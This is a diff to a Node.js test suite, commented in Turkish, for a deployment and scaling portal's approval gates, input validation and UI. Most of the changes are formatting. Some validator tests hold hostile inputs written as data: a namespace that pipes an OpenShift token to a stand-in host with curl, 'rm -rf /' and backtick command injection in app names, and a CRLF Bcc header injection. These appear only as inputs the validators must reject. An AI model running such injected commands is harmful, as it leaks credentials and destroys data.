@@ -49,7 +49,7 @@ function routeSlice(src, method, routePath) {
   // ama `/cancel` deseni `'/cancel/:serverId/:jobId'` ile ESLESMELI. Bu yuzden
   // yoldan sonra ya kapanis tirnagi ya da `/` gelmeli.
   const re = new RegExp(
-    `router\\.${method}\\(\\s*['"]${routePath.replace(/[/]/g, '\\/')}(?=['"]|\\/)`,
+    `router\\.${method}\\(\\s*['"]${routePath.replace(/[/]/g, '\\/')}(?=['"]|\\/)`
   );
   const m = re.exec(src);
   assert.ok(m, `route bulunamadi (bicim mi degisti?): router.${method}('${routePath}')`);
@@ -86,14 +86,14 @@ test('S1: prod DEGILSE kapi ateslenmez (genisletme daraltmaya donusmedi)', () =>
   const overrides = { ocoCheck: { enabled: true } };
   assert.equal(
     gates.isOcoGateApplicable(overrides, { target_environment: 'test' }, { env: 'test' }),
-    false,
+    false
   );
 });
 
 test('S1: ocoCheck kapaliysa hicbir kaynak kapiyi acamaz', () => {
   assert.equal(
     gates.isOcoGateApplicable({ ocoCheck: { enabled: false } }, { env: 'prod' }, { env: 'prod' }),
-    false,
+    false
   );
 });
 
@@ -111,7 +111,7 @@ test('S2a: SMART "gerekli" iken ayar YOKSA is baslatilmaz (fail-closed)', () => 
     ['kapali', { enabled: false, flowKey: 'A', metadataFields: 'K: v' }, true],
     ['flow key yok', { enabled: true, metadataFields: 'K: v' }, true],
     ['alan eslemesi yok', { enabled: true, flowKey: 'A' }, true],
-    ['SMART baglantisi yok', { enabled: true, flowKey: 'A', metadataFields: 'K: v' }, false],
+    ['SMART baglantisi yok', { enabled: true, flowKey: 'A', metadataFields: 'K: v' }, false]
   ]) {
     const missing = launch.smartEksikleri(smartApproval, { smartClientReady: baglanti });
     assert.ok(missing.length > 0, `${ad}: SMART "hazir" sayildi`);
@@ -119,7 +119,7 @@ test('S2a: SMART "gerekli" iken ayar YOKSA is baslatilmaz (fail-closed)', () => 
       action: 'stop',
       executionMode: 'apply',
       environment: 'prod',
-      smart: { mode: 'required', configured: missing.length === 0, missing, adminSkip: false },
+      smart: { mode: 'required', configured: missing.length === 0, missing, adminSkip: false }
     });
     assert.equal(p.blocked && p.blocked.code, 'smart_not_configured', ad);
     assert.equal(p.schedulable, false, `${ad}: engelli istek zamanlanabilir gorunuyor`);
@@ -127,19 +127,19 @@ test('S2a: SMART "gerekli" iken ayar YOKSA is baslatilmaz (fail-closed)', () => 
   assert.deepEqual(
     launch.smartEksikleri(
       { enabled: true, flowKey: 'A', metadataFields: 'K: v' },
-      { smartClientReady: true },
+      { smartClientReady: true }
     ),
-    [],
+    []
   );
   // Route `blocked`i ortak kapidan ONCE tuketir (OCO sorgusu ve zamanlama kaydi ondan sonra).
   const govde = INDEX.slice(
     INDEX.indexOf('async function runScaleXGates'),
-    INDEX.indexOf('async function acquireRestoreLocks'),
+    INDEX.indexOf('async function acquireRestoreLocks')
   );
   const engel = govde.indexOf('if (policy.blocked)');
   assert.ok(
     engel > 0 && engel < govde.indexOf('runChangeGates('),
-    'engel ortak kapidan SONRA tuketiliyor',
+    'engel ortak kapidan SONRA tuketiliyor'
   );
 });
 
@@ -148,7 +148,7 @@ test("S2a: bos ayarin smart-gate'te GERCEKTEN onay gerektirmedigi (fail-closed s
   assert.equal(
     smartGate.isSmartRequired({}, {}),
     false,
-    'bos ayar onay GEREKTIRMIYOR — route kontrolu bu yuzden sart',
+    'bos ayar onay GEREKTIRMIYOR — route kontrolu bu yuzden sart'
   );
   assert.equal(smartGate.isSmartRequired(undefined, {}), false);
 });
@@ -174,33 +174,33 @@ test("S5: /discover de format dogrulamasindan gecer (namespace playbook'a ham gi
 test('S5: kabuk metakarakterli namespace REDDEDILIR', () => {
   assert.throws(
     () => launch.assertValidDiscoveryTargets({ namespace: '; curl evil/$(oc whoami -t) #' }),
-    /Geçersiz namespace/,
+    /Geçersiz namespace/
   );
   assert.throws(
     () => launch.assertValidDiscoveryTargets({ namespace: 'a b' }),
-    /Geçersiz namespace/,
+    /Geçersiz namespace/
   );
   assert.throws(
     () => launch.assertValidDiscoveryTargets({ namespace: 'x'.repeat(64) }),
-    /Geçersiz namespace/,
+    /Geçersiz namespace/
   );
 });
 
 test('S5: kabuk metakarakterli uygulama adi REDDEDILIR', () => {
   assert.throws(
     () => launch.assertValidDiscoveryTargets({ namespace: 'ok', apps: ['a; rm -rf /'] }),
-    /Geçersiz uygulama/,
+    /Geçersiz uygulama/
   );
   assert.throws(
     () => launch.assertValidDiscoveryTargets({ namespace: 'ok', apps: ['api', '`id`'] }),
-    /Geçersiz uygulama/,
+    /Geçersiz uygulama/
   );
 });
 
 test('S5: gecerli girdi gecer ve apps kesifte OPSIYONEL kalir', () => {
   assert.doesNotThrow(() => launch.assertValidDiscoveryTargets({ namespace: 'odeme-prod' }));
   assert.doesNotThrow(() =>
-    launch.assertValidDiscoveryTargets({ namespace: 'odeme-prod', apps: ['payment-api'] }),
+    launch.assertValidDiscoveryTargets({ namespace: 'odeme-prod', apps: ['payment-api'] })
   );
 });
 
@@ -209,7 +209,7 @@ test('S5: gecerli girdi gecer ve apps kesifte OPSIYONEL kalir', () => {
 test("S11: CC'de CRLF (Bcc enjeksiyonu) REDDEDILIR", () => {
   assert.throws(
     () => launch.sanitizeMailCc('ekip@x.com\r\nBcc: disari@saldirgan.com'),
-    /satır sonu/i,
+    /satır sonu/i
   );
   assert.throws(() => launch.sanitizeMailCc('a@x.com\nSubject: sahte'), /satır sonu/i);
   assert.throws(() => launch.sanitizeMailCc('a@x.com\tb'), /satır sonu/i);
@@ -220,7 +220,7 @@ test('S11: adres formati zorunlu, adres sayisi sinirli', () => {
   assert.throws(() => launch.sanitizeMailCc('a@x.com, bozuk@'), /Geçersiz CC/);
   assert.throws(
     () => launch.sanitizeMailCc(Array.from({ length: 11 }, (_, i) => `a${i}@x.com`).join(',')),
-    /en fazla 10/i,
+    /en fazla 10/i
   );
 });
 
@@ -235,7 +235,7 @@ test('S11: route ham mailCc DEGIL, temizlenmis degeri kullanir', () => {
   assert.doesNotMatch(
     INDEX,
     esnek(/const mailCc = String\(req\.body/),
-    'ham .trim() yolu kalmamali',
+    'ham .trim() yolu kalmamali'
   );
 });
 
@@ -248,7 +248,7 @@ test("S6: /adopt kaydin SAHIBINI oturumdan alir, client'tan DEGIL", () => {
   assert.doesNotMatch(
     body,
     /req\.body\?\.stoppedBy/,
-    'client denetim izine baskasinin adini yazamamali',
+    'client denetim izine baskasinin adini yazamamali'
   );
 });
 
@@ -335,12 +335,12 @@ test('OCO: ScaleX pencere kapaliyken SESSIZCE ertelemiyor — kullaniciya soruyo
   assert.doesNotMatch(
     INDEX,
     esnek(/ocoAction: 'later',/),
-    'hala sabit "later" — kullaniciya secim sunulmuyor',
+    'hala sabit "later" — kullaniciya secim sunulmuyor'
   );
   assert.match(
     INDEX,
     /ocoAction === 'schedule' \? 'schedule' : 'later'/,
-    'kullanici secimi gecirilmiyor',
+    'kullanici secimi gecirilmiyor'
   );
   assert.match(INDEX, /ocoAction: req\.body\?\.ocoAction/, 'secim istekten alinmiyor');
 });
@@ -366,7 +366,7 @@ test('OCO: zamanlama ONAY KAPISINI ATLAMIYOR', () => {
   assert.match(
     GATES,
     /if \(!smartAlsoRequired && !preferPortalScheduler\)/,
-    'AWX-native dal `preferPortalScheduler` ile engellenmiyor',
+    'AWX-native dal `preferPortalScheduler` ile engellenmiyor'
   );
 });
 
@@ -393,7 +393,7 @@ test('LIMIT: /history NVARCHAR(MAX) alanlarini cekmez', () => {
   assert.doesNotMatch(
     body,
     esnek(/SELECT TOP 200 \*/),
-    'SELECT * result_json/error_message getirirdi',
+    'SELECT * result_json/error_message getirirdi'
   );
   assert.doesNotMatch(body, /result_json/);
   assert.doesNotMatch(body, /error_message/);
@@ -419,7 +419,7 @@ test('GORUNURLUK: seed ELEMENT BAZINDA idempotent (yeni sayfa mevcut kurulumda g
   assert.match(
     block,
     /INSERT INTO portal_element_visibility \(element_key, principal_type/,
-    'seed, okudugu listeyi yazmiyor',
+    'seed, okudugu listeyi yazmiyor'
   );
   // Eski "tablo TAMAMEN bossa bas" davranisi bu blokta kalmamali.
   assert.doesNotMatch(block, esnek(/if \(any\.recordset\.length\) return;/));
@@ -457,9 +457,15 @@ test("ENV: kodun okudugu her SCALEX_* degiskeni .env.example'da belgeli", () => 
   const used = new Set();
   for (const f of [...files, 'server/db/mssql-setup.cjs']) {
     const src = read(f);
-    for (const m of src.matchAll(/process\.env\.(SCALEX_[A-Z_]+)\b/g)) used.add(m[1]);
-    for (const m of src.matchAll(/process\.env\[['"`](SCALEX_[A-Z_]+)['"`]\]/g)) used.add(m[1]);
-    for (const m of src.matchAll(/env_var_name:\s*['"`](SCALEX_[A-Z_]+)['"`]/g)) used.add(m[1]);
+    for (const m of src.matchAll(/process\.env\.(SCALEX_[A-Z_]+)\b/g)) {
+      used.add(m[1]);
+    }
+    for (const m of src.matchAll(/process\.env\[['"`](SCALEX_[A-Z_]+)['"`]\]/g)) {
+      used.add(m[1]);
+    }
+    for (const m of src.matchAll(/env_var_name:\s*['"`](SCALEX_[A-Z_]+)['"`]/g)) {
+      used.add(m[1]);
+    }
   }
   assert.ok(used.size >= 3, 'en az uc degisken bulunmali');
   const missing = [...used].filter((v) => !envExample.includes(v));
@@ -488,7 +494,7 @@ test('UI: sinir asimi ONIZLEMEDE soylenir ve Calistir pasiflesir', () => {
   assert.match(
     PREVIEW,
     /const blocked = r\.exceedsMaxTargets \|\| !!engel;/,
-    'sinir asimi dugmeyi kapatmiyor',
+    'sinir asimi dugmeyi kapatmiyor'
   );
 });
 
@@ -502,7 +508,7 @@ test('UI: iptal hata verirse buton KILITLI KALMAZ', () => {
   const PAGE = codeOnly(read('src/components/scalex/ScaleXPage.tsx'));
   const cancelFn = PAGE.slice(
     PAGE.indexOf('function cancel()'),
-    PAGE.indexOf('function cancel()') + 500,
+    PAGE.indexOf('function cancel()') + 500
   );
   assert.match(cancelFn, /setCancelling\(false\)/);
 });
@@ -552,7 +558,7 @@ test('S14: /cancel yalnizca ScaleX islerine dokunur', () => {
   // degilmis" demek, isi zaten durdurmus olurdu.
   assert.ok(
     body.indexOf('if (!own.length)') < body.indexOf('cancelJobOnServer'),
-    'kapsam kontrolu cancelJobOnServer cagrisindan ONCE gelmeli',
+    'kapsam kontrolu cancelJobOnServer cagrisindan ONCE gelmeli'
   );
 });
 
@@ -574,10 +580,12 @@ test('UI: mod kartlarinin devre disi gorunumu islem kartlariyla AYNI', () => {
   // `opacity-50 cursor-not-allowed` aliyor, mod kartlari yalnizca `disabled` idi.
   const OP = codeOnly(read('src/components/scalex/steps/OperationStep.tsx'));
   const modeCards = [
-    ...OP.matchAll(/setMode\(["'](?:dry_run|apply)["']\)\}[\s\S]{0,400}?`\}/g),
+    ...OP.matchAll(/setMode\(["'](?:dry_run|apply)["']\)\}[\s\S]{0,400}?`\}/g)
   ].map((m) => m[0]);
   assert.equal(modeCards.length, 2, 'iki mod karti bulunamadi');
-  for (const c of modeCards) assert.match(c, /opacity-50 cursor-not-allowed/);
+  for (const c of modeCards) {
+    assert.match(c, /opacity-50 cursor-not-allowed/);
+  }
 });
 
 test('UI: uygulama adlari listelerde TEKILLESTIRILIYOR', () => {
@@ -586,7 +594,7 @@ test('UI: uygulama adlari listelerde TEKILLESTIRILIYOR', () => {
   const OP = codeOnly(read('src/components/scalex/steps/OperationStep.tsx'));
   assert.match(
     OP,
-    /const uniq = \(ws: typeof picked\) => \[\.\.\.new Set\(ws\.map\(\(w\) => w\.name\)\)\]/,
+    /const uniq = \(ws: typeof picked\) => \[\.\.\.new Set\(ws\.map\(\(w\) => w\.name\)\)\]/
   );
   for (const list of ['notRestorable', 'alreadyStopped', 'withHpa']) {
     assert.match(OP, new RegExp(`const ${list} = uniq\\(`), `${list} tekillestirilmeli`);
@@ -669,7 +677,7 @@ test("UI: panelden geri alma onceki islemin BANNER'ini temizler", () => {
   assert.match(body, /resetRunState\(\)/, 'onceki islemin izleri temizlenmiyor');
   const reset = PAGE.slice(
     PAGE.indexOf('function resetRunState()'),
-    PAGE.indexOf('function restart()'),
+    PAGE.indexOf('function restart()')
   );
   assert.match(norm(reset), /setError\(null\); setNotice\(null\)/, 'banner temizligi kaybolmus');
   assert.match(body, /setOperationTouched\(true\)/, 'geri tusu bos form gostermemeli');
